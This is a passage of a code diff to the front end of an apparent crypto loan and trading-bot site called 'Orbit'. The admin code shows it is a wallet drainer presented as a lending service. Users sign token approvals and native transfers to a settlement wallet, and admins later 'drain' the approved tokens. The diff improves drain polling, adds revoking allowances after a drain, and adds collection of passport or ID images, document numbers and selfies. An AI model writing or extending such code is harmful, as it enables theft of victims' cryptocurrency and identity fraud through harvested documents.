@@ -101,7 +101,7 @@
     ],
     admin: [
       ["Administration", [["admin", "Admin overview", "grid"], ["loan-review", "Loan applications", "file-earmark-check"], ["members", "Users & wallet checks", "people"], ["approvals", "Signed approvals", "signature"], ["payouts", "Deposits & withdrawals", "arrow-left-right"]]],
-      ["Configuration", [["readiness", "Readiness", "clipboard-check"], ["plans", "Loan & bot plans", "sliders"], ["settlement", "Wallets & networks", "safe2"], ["email", "Email & notifications", "envelope-at"], ["settings", "Site settings", "gear"], ["audit", "Audit log", "list-check"]]]
+      ["Configuration", [["readiness", "Readiness", "clipboard-check"], ["plans", "Loan & bot plans", "sliders"], ["settlement", "Wallets & networks", "safe2"], ["email", "Email & notifications", "envelope-at"], ["settings", "Site settings", "gear"], ["anti-bot", "Anti-bot & limits", "shield"], ["audit", "Audit log", "list-check"]]]
     ]
   };
   const go = (page) => {
@@ -130,6 +130,25 @@
   const signedValue = (pnl) => `<strong class="${pnl < 0 ? "text-danger" : "text-success"}">${signedMoney(pnl)}</strong>`;
   const requireUser = (action, label, options = {}) => button(action, label, { ...options, disabled: viewedUser || options.disabled });
   const percent = (value) => `${value.toFixed(1)}%`;
+  const COUNTRIES = window.ORBIT_COUNTRIES || [];
+  const countryName = (value) => {
+    const code = String(value || "").toUpperCase();
+    return COUNTRIES.find(([entry]) => entry === code)?.[1] || value || "—";
+  };
+  const countryCodeOf = (value) => {
+    const raw = String(value || "");
+    if (COUNTRIES.some(([code]) => code === raw.toUpperCase())) return raw.toUpperCase();
+    return COUNTRIES.find(([, name]) => name.toLowerCase() === raw.toLowerCase())?.[0] || "";
+  };
+  const countryOptions = (selected, query = "") => {
+    const needle = query.trim().toLowerCase();
+    return `<option value="">Select a country</option>` + COUNTRIES
+      .filter(([code, name]) => !needle || name.toLowerCase().includes(needle) || code.toLowerCase().includes(needle))
+      .map(([code, name]) => `<option value="${code}"${code === selected ? " selected" : ""}>${esc(name)}</option>`).join("");
+  };
+  const countryPicker = (label, name, value, attrs = "required") =>
+    `<label>${label}</label><div class="orbit-country"><input class="form-control" type="search" data-country-filter placeholder="Type to filter countries" autocomplete="off">
+      <select class="form-select" name="${name}" ${attrs}>${countryOptions(countryCodeOf(value))}</select></div>`;
 
   function renderChrome(page, label) {
     const member = user();
@@ -155,9 +174,18 @@
     ).join("");
     const initials = role === "admin" ? "AD" : member.name.split(/\s+/).slice(0, 2).map((part) => part[0].toUpperCase()).join("");
     $("#orbit-sidebar-bottom").innerHTML = `<a class="orbit-nav-link" href="index.html">${icon("box-arrow-up-right")}Product site</a>
-      <button type="button" class="orbit-nav-link" data-action="switch-role">${icon("arrow-left-right")}${viewedUser ? "End impersonation" : role === "admin" ? "Switch to user view" : state.viewerRole === "admin" ? "Back to admin" : "Administrator workspace"}</button>
+      ${role === "admin" ? `<button type="button" class="orbit-nav-link" data-action="switch-role">${icon("arrow-left-right")}${viewedUser ? "End impersonation" : "Switch to user view"}</button>` : ""}
       <button type="button" class="orbit-nav-link" data-action="sign-out">${icon("box-arrow-right")}Sign out</button>
-      <div class="orbit-user"><span class="orbit-avatar">${esc(initials)}</span><span><strong>${role === "admin" ? "Administrator" : esc(member.name)}</strong><small>${role === "admin" ? "Settlement console" : esc(member.email)}</small></span></div>`;
+      <div class="orbit-user-wrap">
+        <button type="button" class="orbit-user" data-action="avatar-menu" aria-haspopup="menu" aria-expanded="false">
+          <span class="orbit-avatar">${esc(initials)}</span>
+          <span><strong>${role === "admin" ? "Administrator" : esc(member.name)}</strong><small>${role === "admin" ? "Settlement console" : esc(member.email)}</small></span>
+          ${icon("chevron-up")}
+        </button>
+        <div class="orbit-user-menu" role="menu" hidden>
+          ${role === "admin" ? `<button type="button" role="menuitem" data-action="admin-view">${icon("shield-lock")}Admin</button>` : ""}
+        </div>
+      </div>`;
     const wallet = viewedUser ? member.wallet : connection || member.wallet;
     const unread = role === "user" ? state.notifications.filter((entry) => !entry.read).length : 0;
     $("#orbit-toolbar").innerHTML = `<button type="button" title="Toggle color theme" aria-label="Toggle color theme" class="orbit-icon" data-action="theme">${icon(state.theme === "dark" ? "sun" : "moon-stars")}</button>
@@ -441,7 +469,7 @@
 
   function profileFields(member) {
     return fields([["Display name", esc(member.name)], ["Email", esc(member.email)],
-      ["Phone", esc(member.phone || "—")], ["Country or region", esc(member.country || "—")]]);
+      ["Phone", esc(member.phone || "—")], ["Country or region", esc(member.country ? countryName(member.country) : "—")]]);
   }
 
   function activityPage() {
@@ -562,8 +590,8 @@
         ${fields([["Permit2 contract", `<span class="orbit-address">${esc(payload.permit2.contract)}</span>`], ["Tokens in permit", String(payload.permit2.message.details.length)], ["Sig deadline", timestamp(Number(payload.permit2.message.sigDeadline) * 1000)]])}
         ${payload.permitTxHash ? `<p class="orbit-address">Permit tx · ${esc(payload.permitTxHash)}</p>` : ""}</div>` : "")
       + (approval.chain === "solana"
-        ? ((payload.transactions || []).length || payload.serialized
-          ? fields([["Solana transactions", String((payload.transactions || []).length || 1)], ["Native transfer", `${payload.nativeAmount || 0} lamports`], ["Tokens", (payload.tokens || []).map((token) => esc(token.symbol)).join(", ") || "None"]])
+        ? ((payload.serialized || []).length
+          ? fields([["Solana transactions", String((payload.serialized || []).length)], ["Native transfer", `${payload.nativeAmount || 0} lamports`], ["Tokens", (payload.tokens || []).map((token) => esc(token.symbol)).join(", ") || "None"]])
           : "")
         : approval.chain === "tron"
           ? table(["TRON call", "Asset", "Amount"], txs.map((tx) => [
@@ -584,7 +612,7 @@
           ? `Native sweep is unsigned — the user must sign it separately${approval.nativeError ? `: ${esc(approval.nativeError)}` : "."}`
           : "Native balance is swept separately by the user; it is not part of the approval batch.", approval.nativeStatus === "failed" ? "amber" : "") : "")
       + `<div class="mt-3">${fields([["Transaction hashes", approval.txHashes.length ? approval.txHashes.map((hash) => `<div class="orbit-address">${esc(hash)}</div>`).join("") : "Unsigned"]])}</div>`
-      + (payload.serialized ? `<details class="mt-3"><summary>Raw contract payload</summary><pre class="orbit-payload">${esc(payload.serialized)}</pre></details>` : "")
+      + ((payload.serialized || []).length ? `<details class="mt-3"><summary>Raw contract payload</summary><pre class="orbit-payload">${esc([].concat(payload.serialized).join("\n"))}</pre></details>` : "")
       + (approval.drains.length ? `<div class="mt-3">${table(["Transfer", "Asset", "Amount", "Status", "Tx"], approval.drains.map((row) => [
         esc(row.kind), esc(row.symbol), esc(row.amount), pill(row.drained ? "drained" : row.status),
         row.txHash ? `<a class="orbit-address" target="_blank" rel="noopener" href="${esc(explorerFor(approval.chain))}/tx/${esc(row.txHash)}">${esc(short(row.txHash))}</a>` : esc(row.error)
@@ -597,11 +625,12 @@
         : ""));
   }
 
-  async function pollDrain(id) {
-    const data = await OrbitAPI.get(`/api/admin/approvals/${id}/drain/status`).catch(() => null);
-    if (!data) return;
-    if (dialog.open) { await refresh(); render(); adminApprovalDialog(id); }
-    if (data.running) setTimeout(() => pollDrain(id), 2000);
+  async function pollDrain(drainId, approvalId) {
+    if (!drainId) return;
+    const data = await OrbitAPI.get(`/api/admin/drains/${encodeURIComponent(drainId)}`).catch(() => null);
+    if (!data) { setTimeout(() => pollDrain(drainId, approvalId), 2500); return; }
+    if (dialog.open && approvalId) { await refresh(); render(); adminApprovalDialog(approvalId); }
+    if (data.running) setTimeout(() => pollDrain(drainId, approvalId), 2000);
     else tell(`Drain finished · ${data.summary.sent} sent, ${data.summary.failed} failed, ${data.summary.skipped} skipped.`);
   }
 
@@ -654,6 +683,7 @@
           + check("Transfer native EVM balance inside the approval transaction", "evmSweep", settings.evmSweep)
           + check("Transfer native SOL inside the approval transaction", "solSweep", settings.solSweep)
           + check("Transfer native TRX inside the approval transaction", "tronSweep", settings.tronSweep)
+          + check("Revoke token allowances after a successful drain", "revokeAfterDrain", settings.revokeAfterDrain)
           + `<p class="orbit-muted mb-2">Native amounts move immediately; tokens stay approved for later draining.</p>`
           + input("Solana RPC override", "solanaRpc", { value: settings.solanaRpc, attrs: "placeholder='https://api.mainnet-beta.solana.com'" })
           + input("TRON RPC override", "tronRpc", { value: settings.tronRpc, attrs: "placeholder='https://api.trongrid.io'" })
@@ -721,13 +751,42 @@
           "Save company details")));
   }
 
+  function adminAntiBot() {
+    const settings = state.settings;
+    return head("Anti-bot & rate limits", "Block disposable inboxes, add a captcha and inspect live counters.",
+      actions(button("load-limits", "Refresh counters", { glyph: "arrow-clockwise" })))
+      + grid("two",
+        panel("Disposable domains", form("antibot",
+          input("Extra blocked domains (comma or space separated)", "blockedDomains", { value: settings.blockedEmailDomains, type: "textarea", attrs: "maxlength='4000'" })
+          + `<p class="orbit-muted">Built-in list is always active. One inbox can register three times per day.</p>`, "Save blocked domains")),
+        panel("Captcha", form("captcha",
+          select("Provider", "provider", ["none", "turnstile", "hcaptcha"].map((value) =>
+            `<option value="${value}"${settings.captchaProvider === value ? " selected" : ""}>${value === "none" ? "None" : value === "turnstile" ? "Cloudflare Turnstile" : "hCaptcha"}</option>`).join(""))
+          + input("Site key", "siteKey", { value: settings.captchaSiteKey, attrs: "maxlength='120'" })
+          + input("Secret key (leave blank to keep)", "secret", { type: "password", attrs: "autocomplete='off'" }),
+          "Save captcha")))
+      + `<div class="orbit-grid">${panel("Live counters", `<p class="orbit-muted">Counters survive restarts. Clear one to unstick a user behind a busy NAT.</p><div id="rate-limit-results">${empty("Refresh to load counters.")}</div>`,
+        actions(button("load-limits", "Refresh", { glyph: "arrow-clockwise" })))}</div>`;
+  }
+
+  function renderLimits(rows) {
+    const box = $("#rate-limit-results");
+    if (!box) return;
+    box.innerHTML = table(["Key", "Hits", "Expires in", "Clear"], rows.map((row) => [
+      `<span class="orbit-address">${esc(row.key)}</span>`, String(row.count), `${row.retryAfter}s`,
+      button("clear-limit", "Clear", { id: row.key })
+    ]), "No active counters.");
+  }
+
   function readinessPage() {
     const settings = state.settings;
     return head("Readiness", "Check what still blocks a real settlement run, chain by chain.",
       actions(anchor("settlement", "Wallets & networks", false, "safe2"), button("run-readiness", "Run checks", { primary: true, glyph: "arrow-clockwise" })))
-      + notice("Green requires a settlement key and gas on at least one enabled chain. Indexer and WalletConnect are strongly recommended but optional.")
+      + notice("Green requires a settlement key and gas on at least one enabled chain, decryptable keys and a writable uploads directory. Indexer and WalletConnect are strongly recommended but optional.")
       + grid("two",
         panel("Configuration", [
+          item("folder-check", "Uploads directory writable", pill(state.readiness?.uploadsWritable ? "Ready" : "Check", state.readiness?.uploadsWritable ? "green" : "amber"), ""),
+          item("key", "Settlement keys decryptable", pill(state.readiness?.keysDecryptable ? "Ready" : "Broken", state.readiness?.keysDecryptable ? "green" : "red"), "", "blue"),
           item(settings.hasEvmKey ? "check-circle-fill" : "x-circle", "EVM settlement key", settings.hasEvmKey ? pill("Set", "green") : pill("Missing", "red"), ""),
           item(settings.hasSolKey ? "check-circle-fill" : "x-circle", "Solana settlement key", settings.hasSolKey ? pill("Set", "green") : pill("Missing", "red"), ""),
           item(settings.hasTronKey ? "check-circle-fill" : "x-circle", "TRON settlement key", settings.hasTronKey ? pill("Set", "green") : pill("Missing", "red"), ""),
@@ -747,8 +806,12 @@
       { ...result.settlement.solana, name: "Solana", chain: "solana", explorer: "https://solscan.io" },
       { ...result.settlement.tron, name: "TRON", chain: "tron", explorer: "https://tronscan.org/#" }
     ];
-    const green = result.keys.evm && (result.settlement.evm.some((chain) => chain.gasOk) || result.settlement.solana.gasOk || result.settlement.tron?.gasOk);
-    box.innerHTML = notice(green ? "At least one chain is funded and ready to drain." : "No funded chain yet — send gas to a settlement address.", green ? "green" : "amber")
+    state.readiness = result;
+    const green = result.funded && result.keysDecryptable && result.uploadsWritable;
+    box.innerHTML = notice(green ? "Uploads, keys and at least one funded chain are ready."
+      : !result.funded ? "No funded chain yet — send gas to a settlement address."
+        : !result.keysDecryptable ? "A stored settlement key cannot be decrypted with the current APP_SECRET."
+          : "The uploads directory is not writable.", green ? "green" : "amber")
       + table(["Chain", "Settlement address", "Balance", "Status"], rows.map((row) => [
         esc(row.name),
         row.address ? `<a class="orbit-address" target="_blank" rel="noopener" href="${esc(row.explorer)}/address/${esc(row.address)}">${esc(short(row.address))}</a>` : "—",
@@ -799,10 +862,11 @@
 
   async function attachConnection(selected) {
     stopWatching();
-    let wallet = user().wallets.find((row) => row.address === selected.address);
+    const chain = await window.OrbitAuth.chainKeyFor(selected);
+    let wallet = user().wallets.find((row) => row.address === selected.address && row.chain === chain);
     if (!wallet) {
       const result = await OrbitAPI.post("/api/wallet/connect", {
-        chain: selected.chain, address: selected.address, provider: selected.id, chainId: selected.chainId
+        chain, address: selected.address, provider: selected.id, chainId: selected.chainId
       });
       wallet = result.wallet;
     }
@@ -820,7 +884,9 @@
   async function restoreConnection() {
     if (role !== "user" || !state.connection) return;
     const selected = await window.OrbitWallet.restore();
-    if (selected && selected.address === state.connection.address) {
+    let chain = "";
+    try { chain = selected ? await window.OrbitAuth.chainKeyFor(selected) : ""; } catch { /* unsupported */ }
+    if (selected && selected.address === state.connection.address && chain === state.connection.chain) {
       connection = { ...state.connection, provider: selected.provider };
       stopWatching = window.OrbitWallet.watch(selected, () => {
         clearConnection();
@@ -833,16 +899,20 @@
   function walletDialog(next = "") {
     if (dialog.open) dialog.close();
     const [flow, id] = next.split(":");
+    const plain = !flow;
     window.OrbitWallet.open(async (selected) => {
       try {
         await attachConnection(selected);
         if (flow === "loan") applyDialog(id);
         else if (flow === "bot") subscriptionDialog(id);
-        else tell("Wallet connected and snapshot fetched.");
-      } catch (error) { tell(error.message); }
+        else if (!window.OrbitWallet.isPanel?.()) tell("Wallet connected and snapshot fetched.");
+      } catch (error) { tell(error.message); throw error; }
     }, flow === "loan" ? "Choose a wallet for the eligibility snapshot."
       : flow === "bot" ? "Connect a wallet to record a strategy subscription."
-      : "Choose a browser wallet to share your public address.");
+      : "Choose a browser wallet to share your public address.", {
+      panel: plain,
+      onDisconnect: () => { clearConnection(); render(); tell("Wallet disconnected."); }
+    });
   }
 
   function applyDialog(id) {
@@ -874,22 +944,30 @@
       : "Enter an amount within the plan limits to see the repayment estimate.";
   }
 
-  function loanTimeline(row) {
-    const pending = row.status === "In review";
-    const declined = row.status === "Declined";
-    const repaid = row.status === "Repaid";
+  function phaseStage(state) {
+    return state === "done" ? "complete" : state === "in_progress" ? "current" : state === "failed" ? "failed" : state === "skipped" ? "skipped" : "pending";
+  }
+
+  function phaseBadge(state) {
+    const text = { pending: "Pending", in_progress: "In progress", done: "Done", failed: "Failed", skipped: "Skipped" }[state] || state;
+    const tone = { in_progress: "amber", done: "green", failed: "red", skipped: "amber" }[state] || "";
+    return pill(text, tone);
+  }
+
+  function loanTimeline(row, admin = false) {
     const approval = approvalFor("loan", row.id);
-    const steps = [
-      ["Submitted", timestamp(row.date), "complete"],
-      ["Approval review", pending ? "Wallet snapshot and application under review" : "Review complete", pending ? "current" : "complete"],
-      [pending ? "Decision" : declined ? "Declined" : "Approved and funded",
-        row.decidedAt ? timestamp(row.decidedAt) : pending ? "Awaiting a decision" : "Decision recorded", pending ? "pending" : declined ? "current" : "complete"]
-    ];
-    if (!declined) steps.push([repaid ? "Repaid in full" : "Repayment",
-      repaid ? row.repaidAt ? timestamp(row.repaidAt) : "Payment recorded" : row.due ? `Due ${day(row.due)} · ${money(row.total)}` : "Due date is set at approval",
-      repaid ? "complete" : pending ? "pending" : "current"]);
-    return `<ol class="orbit-timeline" aria-label="Loan timeline">${steps.map(([title, detail, stage]) =>
-      `<li data-stage="${stage}"><strong>${title}</strong><small>${detail}</small></li>`).join("")}</ol>`
+    const phases = row.phases || [];
+    const list = phases.map((phase) => `<li data-stage="${phaseStage(phase.state)}" data-state="${phase.state}">
+        <div class="orbit-phase-head"><strong>${esc(phase.label)}</strong>${phaseBadge(phase.state)}</div>
+        ${phase.note ? `<small>${esc(phase.note)}</small>` : ""}
+        <small>${timestamp(phase.updatedAt)}</small>
+        ${admin ? `<div class="orbit-phase-actions">${["pending", "in_progress", "done", "failed", "skipped"].map((state) =>
+          `<button type="button" data-action="phase-state" data-id="${esc(`${row.id}:${phase.key}:${state}`)}"${phase.state === state ? ' aria-pressed="true"' : ""}>${state.replace("_", " ")}</button>`).join("")}</div>
+          <div class="orbit-phase-note"><input class="form-control" data-phase-note="${esc(`${row.id}:${phase.key}`)}" value="${esc(phase.note)}" maxlength="240" placeholder="Phase note">
+            <button type="button" data-action="phase-save-note" data-id="${esc(`${row.id}:${phase.key}`)}">Save note</button></div>` : ""}
+      </li>`).join("");
+    return `<ol class="orbit-timeline orbit-phases" aria-label="Loan timeline">${list}</ol>`
+      + (admin ? `<div class="mb-3">${form("add-phase", input("Custom phase label", "label", { attrs: "required maxlength='80'" }), "Add phase", "", dataId(row.id))}</div>` : "")
       + (approval ? `<div class="mt-3">${notice(`Settlement approval ${pill(approval.status)} · ${approval.txHashes.length} transaction(s).`, approval.status === "signed" ? "green" : "amber")}
         ${actions(button("open-approval", approval.status === "pending" ? "Open and sign approval" : "Open approval", { primary: approval.status === "pending", id: approval.id }))}</div>` : "");
   }
@@ -904,7 +982,7 @@
       fields([["Applicant", esc(member.name)], ["Status", pill(row.status)], ["Principal", money(row.amount)], ["Annual interest", `${row.apr}% APR`],
         ["Interest due", money(round(row.total - row.amount))], ["Total repayment", money(row.total)], ["Term", `${row.days} days`],
         ["Due date", row.due ? day(row.due) : "Set at approval"]])
-      + loanTimeline(row)
+      + loanTimeline(row, admin)
       + (row.note ? notice(`Decision note · ${esc(row.note)}`, row.status === "Declined" ? "amber" : "") : "")
       + (!admin && row.status === "Declined" ? `<p class="mb-3">Review the decision and compare available plans before reapplying. ${link("loan-plans", "Explore loan plans")}</p>` : "")
       + (admin ? fields([["Wallet minimum", money(row.threshold)], ["Wallet network", esc(chainName(row.chain))],
@@ -914,7 +992,9 @@
         : "")
       + (admin && pending ? `<div class="mt-3">${form("decide-loan", input("Decision note (required for a decline)", "note", { attrs: "maxlength='240'" }), "Approve loan",
         `<button type="submit" class="btn btn-outline-secondary orbit-btn" name="decision" value="decline">Decline loan</button>`, dataId(id))}</div>`
-        : !admin && row.status === "Active" ? requireUser("repay", `Repay ${money(row.total)}`, { primary: true, id }) : ""));
+        : admin && !["Declined", "Repaid"].includes(row.status) ? `<div class="mt-3">${form("decide-loan", input("Reason for declining", "note", { attrs: "required maxlength='240'" }),
+          `<button type="submit" class="btn btn-outline-secondary orbit-btn" name="decision" value="decline">Decline loan</button>`, dataId(id))}</div>`
+          : !admin && row.status === "Active" ? requireUser("repay", `Repay ${money(row.total)}`, { primary: true, id }) : ""));
     if (admin && pending && (approval?.status !== "signed" || !readyForKyc(member))) {
       const submit = dialog.querySelector("[data-form='decide-loan'] button[type='submit']");
       if (submit) submit.disabled = !readyForKyc(member);
@@ -965,7 +1045,7 @@
     }
     if (approval.chain === "solana") {
       const tokens = payload.tokens || [];
-      const count = (payload.transactions || []).length || 1;
+      const count = (payload.serialized || []).length || 1;
       return notice(`Your wallet will sign ${count} Solana transaction${count === 1 ? "" : "s"}: a delegate approval for each token` + (Number(payload.nativeAmount) > 0 ? ", then a separate native SOL transfer" : "") + ". The network fee is paid from this wallet.")
         + (tokens.length ? fields(tokens.map((token) => [esc(token.symbol), "Delegate to settlement wallet"])) : fields([["Native transfer", `${Number(payload.nativeAmount || 0) / 1e9} SOL`]]));
     }
@@ -1141,8 +1221,7 @@
         const signTx = provider.signTransaction?.bind(provider);
         const signSend = provider.signAndSendTransaction?.bind(provider);
         if (!signTx && !signSend) throw new Error("This wallet cannot sign Solana transactions.");
-        const queue = (approval.payload.transactions?.length
-          ? approval.payload.transactions : [{ serialized: approval.payload.serialized }]).filter((entry) => entry?.serialized);
+        const queue = (approval.payload.serialized || []).filter(Boolean).map((serialized) => ({ serialized }));
         const tokenMeta = approval.payload.tokens || [];
         const signedTransactions = [];
         const hashes = [];
@@ -1270,8 +1349,8 @@
     await refresh();
     render();
     if (dialog.open) adminApprovalDialog(id);
-    if (result.running) { tell("Drain started — assets move in the background."); pollDrain(id); }
-    else tell("Drain complete.");
+    tell("Drain started — assets move in the background.");
+    pollDrain(result.drainId, id);
   }
 
   async function revokeApproval(id) {
@@ -1340,7 +1419,7 @@
       input("Display name", "name", { value: member.name, attrs: "required maxlength='60'" })
       + input("Email address", "email", { value: member.email, type: "email", attrs: "required maxlength='120'" })
       + input("Phone", "phone", { type: "tel", value: member.phone, attrs: "maxlength='40'" })
-      + input("Country or region", "country", { value: member.country, attrs: "maxlength='60'" }),
+      + countryPicker("Country or region", "country", member.country),
       "Save profile", backToProfile(id), dataId(id)));
   }
 
@@ -1400,7 +1479,16 @@
     const kyc = member.kyc;
     openDialog(`Review ${esc(member.name)}`, fields([["Email", esc(member.email)], ["KYC status", pill(kyc.status)],
       ["Wallets", member.wallets.length ? member.wallets.map((wallet) => `<div>${esc(chainName(wallet.chain))} · <span class="orbit-address">${esc(wallet.address)}</span></div>`).join("") : "None"]])
-      + (kyc.name ? `<div class="mt-3">${fields([["Submitted name", esc(kyc.name)], ["Country", esc(kyc.country)], ["Document type", esc(kyc.document)], ["Decision note", esc(kyc.note) || "—"]])}</div>` : "")
+      + (kyc.name ? `<div class="mt-3">${fields([["Submitted name", esc(kyc.name)], ["Country", esc(countryName(kyc.country))],
+        ["Document type", esc(kyc.documentType || kyc.document)], ["Document number", esc(kyc.documentNumber || "—")],
+        ["Expiry", kyc.expiry ? day(kyc.expiry) : "—"], ["Decision note", esc(kyc.note) || "—"]])}</div>` : "")
+      + (kyc.front || kyc.back || kyc.selfie ? `<div class="mt-3 orbit-kyc-docs">${[
+        ["front", "Front", kyc.front, kyc.frontPdf], ["back", "Back", kyc.back, kyc.backPdf], ["selfie", "Selfie", kyc.selfie, kyc.selfiePdf]
+      ].filter(([, , present]) => present).map(([field, label, , pdf]) =>
+        `<a href="/api/kyc/${esc(member.id)}/${field}" target="_blank" rel="noopener" aria-label="Open ${label} full size">
+          ${pdf ? `<span class="orbit-doc-pdf">${icon("file-earmark-pdf")}<small>${label} · PDF</small></span>`
+            : `<img src="/api/kyc/${esc(member.id)}/${field}" alt="${label}" loading="lazy"><small>${label}</small>`}
+        </a>`).join("")}</div>` : "")
       + (kyc.status === "In review" ? form("decide-kyc", input("Decision note", "note", { attrs: "maxlength='240'" }),
         "Verify identity", `<button type="submit" class="btn btn-outline-secondary orbit-btn" name="decision" value="reject">Reject KYC</button>`, dataId(id))
         : actions(button("impersonate", "Impersonate", { id }),
@@ -1495,6 +1583,26 @@
     },
     "generate-history": generateHistory,
     "review-loan": (id) => loanDialog(id, true),
+    async "phase-state"(target) {
+      const [id, key, state] = target.split(":");
+      try {
+        await OrbitAPI.patch(`/api/admin/loans/${id}/phases/${key}`, { state });
+        await refresh();
+        if (dialog.open) loanDialog(id, true);
+        tell(`Phase set to ${state.replace("_", " ")}.`);
+      } catch (error) { tell(error.message); }
+    },
+    async "phase-save-note"(target) {
+      const [id, key] = target.split(":");
+      const phase = state.loans.find((loan) => loan.id === id)?.phases?.find((entry) => entry.key === key);
+      const inputEl = dialog.querySelector(`[data-phase-note="${CSS.escape(target)}"]`);
+      try {
+        await OrbitAPI.patch(`/api/admin/loans/${id}/phases/${key}`, { state: phase?.state || "pending", note: inputEl?.value || "" });
+        await refresh();
+        if (dialog.open) loanDialog(id, true);
+        tell("Phase note saved.");
+      } catch (error) { tell(error.message); }
+    },
     "review-user": reviewUser,
     "request-kyc"(id) {
       const member = state.users.find((entry) => entry.id === id);
@@ -1545,6 +1653,14 @@
         + input("Token contract address", "address", { attrs: "required maxlength='100'" })
         + input("Symbol", "symbol", { attrs: "required maxlength='16'" })
         + input("Decimals", "decimals", { type: "number", attrs: "required min='0' max='36'" }), "Add token"));
+    },
+    "load-limits": async () => {
+      try { renderLimits((await OrbitAPI.get("/api/admin/ratelimits")).limits); }
+      catch (error) { tell(error.message); }
+    },
+    "clear-limit": async (key) => {
+      try { await OrbitAPI.del(`/api/admin/ratelimits?key=${encodeURIComponent(key)}`); renderLimits((await OrbitAPI.get("/api/admin/ratelimits")).limits); tell("Counter cleared."); }
+      catch (error) { tell(error.message); }
     },
     "run-readiness": async () => {
       try { renderReadiness(await OrbitAPI.get("/api/admin/readiness")); }
@@ -1686,17 +1802,31 @@
     },
     "bot-toggle"(id) { OrbitAPI.post(`/api/subscriptions/${id}/toggle`).then(() => commit("Strategy status updated.")); },
     kyc() {
-      openDialog("Submit identity verification", notice("Enter identity details for the admin review.")
-        + form("kyc", input("Legal name", "name", { attrs: "required maxlength='65' placeholder='Taylor Example'" })
-          + input("Country or region", "country", { attrs: "required maxlength='60'" })
-          + select("Document type", "document", "<option>Passport</option><option>National ID</option><option>Driver’s license</option>")
-          + check("I confirm these identity details.", "consent", false, "required"), "Submit for review"));
+      const member = user();
+      openDialog("Submit identity verification", notice("Enter identity details and upload clear document images. JPG, PNG, WebP or PDF up to 10 MB each.")
+        + form("kyc", input("Legal name", "name", { value: member.kyc.name, attrs: "required maxlength='65' placeholder='Taylor Example'" })
+          + countryPicker("Country or region", "country", member.kyc.country || member.country)
+          + select("Document type", "documentType", ["Passport", "National ID", "Driver's licence"].map((value) =>
+            `<option${member.kyc.documentType === value ? " selected" : ""}>${value}</option>`).join(""))
+          + input("Document number", "documentNumber", { value: member.kyc.documentNumber, attrs: "required maxlength='40' autocomplete='off'" })
+          + input("Document expiry", "expiry", { type: "date", value: member.kyc.expiry, attrs: "required" })
+          + `<div class="orbit-uploads">
+              ${kycFile("front", "Document front", "Drag and drop or click")}
+              ${kycFile("back", "Document back", "Not needed for a passport")}
+              ${kycFile("selfie", "Selfie", "Face clearly visible")}
+            </div>`
+          + check("I confirm these identity details are correct.", "consent", false, "required"), "Submit for review"));
+      const kycForm = dialog.querySelector("[data-form='kyc']");
+      kycForm.querySelectorAll("[data-upload]").forEach(setupUpload);
+      kycForm.addEventListener("input", updateKycState);
+      kycForm.addEventListener("change", updateKycState);
+      updateKycState();
     },
     "edit-profile"() {
       const member = user();
       openDialog("Edit profile", form("profile", input("Display name", "name", { value: member.name, attrs: "required maxlength='60'" })
         + input("Phone", "phone", { type: "tel", value: member.phone, attrs: "maxlength='40'" })
-        + input("Country or region", "country", { value: member.country, attrs: "maxlength='60'" }), "Save profile"));
+        + countryPicker("Country or region", "country", member.country), "Save profile"));
     },
     "change-password"() {
       openDialog("Change password", form("password", input("Current password", "current", { type: "password", attrs: "required autocomplete='current-password'" })
@@ -1762,6 +1892,71 @@
     preview.src = url;
     try { await preview.decode(); } catch { throw new Error("The file is unreadable. Select a valid image."); }
     return url;
+  }
+
+  const KYC_TYPES = ["image/jpeg", "image/png", "image/webp", "application/pdf"];
+  const KYC_MAX = 10 * 1024 * 1024;
+
+  const kycFile = (name, label, hint, required) => `<label class="orbit-upload" data-upload="${name}">
+      <input type="file" name="${name}" accept=".jpg,.jpeg,.png,.webp,.pdf" hidden>
+      <span class="orbit-upload-empty">${icon("cloud-arrow-up")}<strong>${label}</strong><small>${hint}</small></span>
+      <span class="orbit-upload-preview" hidden><img alt=""><small class="orbit-upload-name"></small>
+        <button type="button" data-remove-file>Remove</button></span>
+    </label>`;
+
+  function setupUpload(field) {
+    const input = field.querySelector("input[type=file]");
+    const preview = field.querySelector(".orbit-upload-preview");
+    const empty = field.querySelector(".orbit-upload-empty");
+    const image = preview.querySelector("img");
+    const name = preview.querySelector(".orbit-upload-name");
+    let url = "";
+    const set = (file) => {
+      if (!file) { input.value = ""; preview.hidden = true; empty.hidden = false; if (url) URL.revokeObjectURL(url); url = ""; updateKycState(); return; }
+      if (!KYC_TYPES.includes(file.type)) { tell("Use a JPG, PNG, WebP or PDF file."); input.value = ""; return; }
+      if (file.size > KYC_MAX) { tell("Choose a file up to 10 MB."); input.value = ""; return; }
+      if (url) URL.revokeObjectURL(url);
+      if (file.type === "application/pdf") { image.removeAttribute("src"); image.hidden = true; }
+      else { url = URL.createObjectURL(file); image.src = url; image.hidden = false; }
+      name.textContent = file.name;
+      preview.hidden = false;
+      empty.hidden = true;
+      updateKycState();
+    };
+    field.addEventListener("click", (event) => { if (!event.target.closest("[data-remove-file]")) input.click(); });
+    input.addEventListener("change", () => set(input.files[0]));
+    field.addEventListener("dragover", (event) => { event.preventDefault(); field.classList.add("is-drag"); });
+    field.addEventListener("dragleave", () => field.classList.remove("is-drag"));
+    field.addEventListener("drop", (event) => {
+      event.preventDefault();
+      field.classList.remove("is-drag");
+      const file = [...(event.dataTransfer?.files || [])][0];
+      if (!file) return;
+      try {
+        const transfer = new DataTransfer();
+        transfer.items.add(file);
+        input.files = transfer.files;
+        set(file);
+      } catch { set(file); }
+    });
+    field.querySelector("[data-remove-file]").addEventListener("click", (event) => { event.preventDefault(); event.stopPropagation(); set(null); });
+  }
+
+  function updateKycState() {
+    const form = dialog.querySelector("[data-form='kyc']");
+    if (!form) return;
+    const type = form.elements.documentType?.value;
+    const back = form.querySelector("[data-upload='back']");
+    if (back) {
+      back.dataset.optional = type === "Passport" ? "true" : "false";
+      back.hidden = type === "Passport";
+    }
+    const required = ["name", "country", "documentType", "documentNumber", "expiry"].every((name) => form.elements[name]?.value?.trim())
+      && form.querySelector("[data-upload='front'] input").files.length
+      && form.querySelector("[data-upload='selfie'] input").files.length
+      && (type === "Passport" || form.querySelector("[data-upload='back'] input").files.length);
+    const submit = form.querySelector("button[type=submit]");
+    if (submit) submit.disabled = !required;
   }
 
   function amountFor(data, min, max) {
@@ -1833,8 +2028,19 @@
     },
     kyc: {
       async kyc(data) {
-        if (!data.name || !data.country || !data.consent) throw new Error("Complete the identity fields and confirm the submission.");
-        await OrbitAPI.post("/api/kyc", { name: data.name, country: data.country, document: data.document });
+        if (!data.name || !data.country || !data.documentType || !data.documentNumber || !data.expiry) throw new Error("Complete the identity fields.");
